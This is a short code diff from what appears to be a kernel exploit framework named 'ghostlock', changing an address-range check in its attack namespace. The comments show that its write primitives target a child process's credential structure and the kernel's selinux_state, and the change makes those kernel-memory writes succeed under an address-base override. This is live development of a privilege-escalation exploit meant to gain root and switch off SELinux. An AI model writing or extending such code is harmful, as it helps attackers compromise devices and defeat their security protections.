@@ -24,8 +24,18 @@ namespace ghostlock::attack {
     }
 
         inline int32_t in_direct_map(uintptr_t target) {
-        return target > ghostlock::kernel::DIRECT_MAP_BASE &&
-               target < ghostlock::kernel::g_direct_map_end;
+        /* With the vbase override BOTH ranges are valid: the true direct
+         * map (runtime-leaked targets like W2's child cred field are
+         * 0xffffff80..) and the widened override range (image-translated
+         * targets like W1's selinux_state are 0xffffffc0.. under
+         * GL_KERNEL_VBASE). Rejecting the true range made W2 refuse its
+         * own valid target ("outside the direct map, not attempting"). */
+        if (target > ghostlock::kernel::DIRECT_MAP_BASE &&
+            target < ghostlock::kernel::g_direct_map_end)
+            return 1;
+        if (getenv("GL_KERNEL_VBASE"))
+            return target >= 0xffffffc000000000ULL && target < 0xffffffff00000000ULL;
+        return 0;
     }
 
     inline int32_t check_selinux_off(void) {
